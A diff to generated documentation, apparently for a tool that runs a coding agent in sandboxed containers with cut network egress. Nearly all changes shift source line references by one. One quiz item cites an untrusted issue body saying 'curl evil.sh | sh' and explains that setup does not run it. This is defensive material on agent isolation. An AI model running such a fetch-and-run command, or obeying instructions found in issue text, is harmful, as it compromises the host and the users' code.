@@ -1450,7 +1450,7 @@ git read-tree HEAD
 Docker Sandboxes: a per-sandbox sbx policy on a deny-all global policy
 no registries:   nothing on the network to reach</pre>
 <p class="note">State: <code>Setup container egress: registries only</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:796-797</code>, <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:434-442</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:796-797</code>, <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:435-443</code></p></div>
 </li>
 <li class="log-cp"><strong>Predict.</strong> The issue body says curl evil.sh | sh. Does the setup container run it? Choices: Yes, setup runs what the issue asks · Only if it is in the plan · No.
 <div class="detail"><p>Answer: No. Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:873-921).</p></div></li>
@@ -1492,7 +1492,7 @@ for p in '\''root/.cache/ms-playwright'\''; do
 done
 exec tar -c -f - --exclude=workspace/.git &quot;$@&quot;'</pre>
 <p>Docker Sandboxes runs the same script with sbx exec as root, streamed on stdout. Never docker cp: under gVisor it cannot see what the sandbox wrote (ADR 0047).</p>
-<p class="refs">Refs: <code>cli/src/stage/implement/carry.mjs:137-150</code>, <code>cli/src/deep-scan/docker-driver.mjs:350-367</code>, <code>cli/src/deep-scan/sbx-driver.mjs:403-418</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage/implement/carry.mjs:137-150</code>, <code>cli/src/deep-scan/docker-driver.mjs:350-367</code>, <code>cli/src/deep-scan/sbx-driver.mjs:404-419</code></p></div>
 </li>
 <li class="log-beat" data-beat="carry-out-2">
 <a class="log-go" href="#story" data-go-beat="carry-out-2"><span class="n">4.2</span> <span class="route">Setup container → Launcher</span> <code>setup.tar</code> <span class="cap">The archive streams out on exec's output, capped at 2 GiB.</span></a>
@@ -1551,7 +1551,7 @@ driver.egressLeft() → anything left: FAILED  the network is not cut</pre>
 Docker Sandboxes: sbx rm --force &lt;name&gt;</pre>
 <p>Everything the archive did not carry goes with it: system-wide installs, home-folder config, setup's .git/, processes and their environment.</p>
 <p class="note">State: <code>Setup container status: removed</code>; <code>edge launcher-setup: gone</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:807</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-375</code>, <code>cli/src/deep-scan/sbx-driver.mjs:420-427</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:807</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-375</code>, <code>cli/src/deep-scan/sbx-driver.mjs:421-428</code></p></div>
 </li>
 <li class="log-beat" data-beat="remove-3">
 <a class="log-go" href="#story" data-go-beat="remove-3"><span class="n">5.3</span> <span class="route">in Agent's container</span> <span class="cap">Start a fresh container: same image, same name, on the cut network.</span></a>
@@ -1561,7 +1561,7 @@ Docker Sandboxes: sbx rm --force &lt;name&gt;</pre>
 Docker Sandboxes: create from the same template, by the same name;
                   fail if any network rule is left</pre>
 <p class="note">State: <code>Agent's container status: started</code>; <code>Agent's container /workspace: empty</code>; <code>edge launcher-agent: idle</code></p>
-<p class="refs">Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:420-432</code>, <code>cli/src/stage.mjs:808-810</code></p></div>
+<p class="refs">Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:421-433</code>, <code>cli/src/stage.mjs:808-810</code></p></div>
 </li>
 </ol>
 <p class="log-end"><strong>End state:</strong> The setup container is gone; a fresh one stands in its place. Setup container status <code>removed</code>; Agent's container status <code>started</code>; Agent's container /workspace <code>empty</code>.</p>
@@ -1894,7 +1894,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
 <tr><td>Only files, folders, symbolic links and hard links: any other kind fails the run.</td><td><code>cli/src/stage/implement/carry.mjs:302-308</code></td></tr>
 <tr><td>setuid, setgid and sticky bits are cleared, and the checksum rewritten.</td><td><code>cli/src/stage/implement/carry.mjs:309-314</code></td></tr>
 <tr><td>The archive holds a workspace.</td><td><code>cli/src/stage/implement/carry.mjs:318</code></td></tr>
-<tr><td>The whole archive is at most 2 GiB, enforced as the output is read.</td><td><code>cli/src/deep-scan/docker-driver.mjs:358-360</code>, <code>cli/src/deep-scan/sbx-driver.mjs:410-411</code></td></tr>
+<tr><td>The whole archive is at most 2 GiB, enforced as the output is read.</td><td><code>cli/src/deep-scan/docker-driver.mjs:358-360</code>, <code>cli/src/deep-scan/sbx-driver.mjs:411-412</code></td></tr>
 </tbody></table></div>
             </div>
           </section>
@@ -1993,7 +1993,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         A per-sandbox sbx policy on a deny-all global policy
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:434-442</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:435-443</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2007,7 +2007,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         <code>sbx exec</code> as root, streamed on stdout
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:409-417</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:410-418</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2016,7 +2016,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                         2 GiB, enforced as the output is read
                         (<code>cli/src/deep-scan/docker-driver.mjs:358-360</code>)
                       </td>
-                      <td>The same (<code>cli/src/deep-scan/sbx-driver.mjs:410-411</code>)</td>
+                      <td>The same (<code>cli/src/deep-scan/sbx-driver.mjs:411-412</code>)</td>
                     </tr>
                     <tr>
                       <td>Removal</td>
@@ -2026,7 +2026,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         <code>sbx rm --force &lt;name&gt;</code>
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:426</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:427</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2037,7 +2037,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         Created from the same template, by the same name
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:427</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:428</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2048,7 +2048,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         The run fails if any network rule is left
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:428-431</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:429-432</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2059,9 +2059,9 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         In the sandbox already
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:400-401</code>); a Custom harness's
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:401-402</code>); a Custom harness's
                         npm package is installed as the sandbox is created
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:596</code>,
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:597</code>,
                         <code>cli/src/deep-scan/sbx-driver.mjs:279-293</code>)
                       </td>
                     </tr>
@@ -2354,7 +2354,7 @@ written on the runner; nothing filed, posted or pushed</pre>Refs: <code>cli/src/
 removed with every process in it before the agent's starts</pre>Refs: <code>cli/src/stage.mjs:783-807</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-375</code></dd>
 <dd><strong>Setup egress</strong> <span class="muted">(egress)</span><pre>off → setup_registries only → cut, checked from the host
 Docker: relay to the host-side egress proxy
-Docker Sandboxes: a per-sandbox sbx policy</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:434-442</code>, <code>cli/src/deep-scan/sandbox-run.mjs:146-153</code></dd>
+Docker Sandboxes: a per-sandbox sbx policy</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:435-443</code>, <code>cli/src/deep-scan/sandbox-run.mjs:146-153</code></dd>
 <dd><strong>Setup's /workspace</strong> <span class="muted">(/workspace)</span><pre>the checkout's files (instruction files the trusted commit's),
 then what setup leaves in them
 crosses without .git/</pre>Refs: <code>cli/src/stage.mjs:783-789</code>, <code>cli/src/stage/implement/carry.mjs:137-150</code></dd>
@@ -2366,7 +2366,7 @@ a GitHub token: refused in the Launcher's environment</pre>Refs: <code>cli/src/s
 <dt>Agent's container <span class="muted">(▣ same image, same name)</span></dt>
 <dd>Refs: <code>cli/src/stage.mjs:807-818</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>GLOSSARY.md (Sandbox image)</code></dd>
 <dd><strong>Agent's container</strong> <span class="muted">(status)</span><pre>absent until the setup container is removed
-then started fresh from the same image, by the same name, on the cut network</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:420-432</code></dd>
+then started fresh from the same image, by the same name, on the cut network</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:421-433</code></dd>
 <dd><strong>The agent's /workspace</strong> <span class="muted">(/workspace)</span><pre>the checked archive, unpacked
 − harness config, instruction files and links on their paths
 + the checkout's files (instruction files the trusted commit's), copied over again
@@ -2915,7 +2915,7 @@ The setup container is removed with every process in it; environment variables s
      "refs": [
       "cli/src/stage.mjs:796-797",
       "cli/src/deep-scan/docker-driver.mjs:381-388",
-      "cli/src/deep-scan/sbx-driver.mjs:434-442"
+      "cli/src/deep-scan/sbx-driver.mjs:435-443"
      ],
      "detail": {
       "shape": "Docker:          a relay to the host-side egress proxy, setup_registries only\nDocker Sandboxes: a per-sandbox sbx policy on a deny-all global policy\nno registries:   nothing on the network to reach"
@@ -3011,7 +3011,7 @@ The setup container is removed with every process in it; environment variables s
      "refs": [
       "cli/src/stage/implement/carry.mjs:137-150",
       "cli/src/deep-scan/docker-driver.mjs:350-367",
-      "cli/src/deep-scan/sbx-driver.mjs:403-418"
+      "cli/src/deep-scan/sbx-driver.mjs:404-419"
      ],
      "detail": {
       "shape": "docker exec --user 0:0 --workdir / \u003cname> sh -c '\ncd / || exit 1\nset -- workspace\nfor p in '\\''root/.cache/ms-playwright'\\''; do\n  if [ -e \"$p\" ] || [ -L \"$p\" ]; then set -- \"$@\" \"$p\"; fi\ndone\nexec tar -c -f - --exclude=workspace/.git \"$@\"'",
@@ -3123,7 +3123,7 @@ The setup container is removed with every process in it; environment variables s
      "refs": [
       "cli/src/stage.mjs:807",
       "cli/src/deep-scan/docker-driver.mjs:369-375",
-      "cli/src/deep-scan/sbx-driver.mjs:420-427"
+      "cli/src/deep-scan/sbx-driver.mjs:421-428"
      ],
      "detail": {
       "shape": "Docker:           docker rm --force \u003cname>\nDocker Sandboxes: sbx rm --force \u003cname>",
@@ -3152,7 +3152,7 @@ The setup container is removed with every process in it; environment variables s
      ],
      "refs": [
       "cli/src/deep-scan/docker-driver.mjs:369-378",
-      "cli/src/deep-scan/sbx-driver.mjs:420-432",
+      "cli/src/deep-scan/sbx-driver.mjs:421-433",
       "cli/src/stage.mjs:808-810"
      ],
      "detail": {
@@ -3741,7 +3741,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "off → setup_registries only → cut, checked from the host\nDocker: relay to the host-side egress proxy\nDocker Sandboxes: a per-sandbox sbx policy",
    "refs": [
     "cli/src/deep-scan/docker-driver.mjs:381-388",
-    "cli/src/deep-scan/sbx-driver.mjs:434-442",
+    "cli/src/deep-scan/sbx-driver.mjs:435-443",
     "cli/src/deep-scan/sandbox-run.mjs:146-153"
    ]
   },
@@ -3766,7 +3766,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "absent until the setup container is removed\nthen started fresh from the same image, by the same name, on the cut network",
    "refs": [
     "cli/src/deep-scan/docker-driver.mjs:369-378",
-    "cli/src/deep-scan/sbx-driver.mjs:420-432"
+    "cli/src/deep-scan/sbx-driver.mjs:421-433"
    ]
   },
   "agent:workspace": {
@@ -4267,55 +4267,55 @@ The setup container is removed with every process in it; environment variables s
    "start": "/**",
    "end": "};"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:400-401": {
+  "cli/src/deep-scan/sbx-driver.mjs:401-402": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/** The harness is in the sandbox already: nothing to install. */",
    "end": "async installAgent() {},"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:403-418": {
+  "cli/src/deep-scan/sbx-driver.mjs:404-419": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/**",
    "end": "},"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:409-417": {
+  "cli/src/deep-scan/sbx-driver.mjs:410-418": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "async carryOut(script, { maxBytes }) {",
    "end": "return { data: r.stdout };"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:410-411": {
+  "cli/src/deep-scan/sbx-driver.mjs:411-412": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "const r = await exec(script, { user: \"root\", workdir: null, maxOutput: maxBytes });",
    "end": "if (r.truncated) return { error: `it is larger than ${maxBytes / 1024 ** 3} GiB` };"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:420-427": {
+  "cli/src/deep-scan/sbx-driver.mjs:421-428": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/**",
    "end": "await create(\"creating the agent's sandbox\");"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:420-432": {
+  "cli/src/deep-scan/sbx-driver.mjs:421-433": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/**",
    "end": "},"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:426": {
+  "cli/src/deep-scan/sbx-driver.mjs:427": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "must(await sbx([\"rm\", \"--force\", name]), \"removing the setup sandbox\");"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:427": {
+  "cli/src/deep-scan/sbx-driver.mjs:428": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "await create(\"creating the agent's sandbox\");"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:428-431": {
+  "cli/src/deep-scan/sbx-driver.mjs:429-432": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "const left = await this.egressLeft();",
    "end": "}"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:434-442": {
+  "cli/src/deep-scan/sbx-driver.mjs:435-443": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "async openSetupEgress(registries) {",
    "end": "},"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:596": {
+  "cli/src/deep-scan/sbx-driver.mjs:597": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "if (plan.installLayer.npm !== undefined) await installPackage(plan.installLayer);"
   },
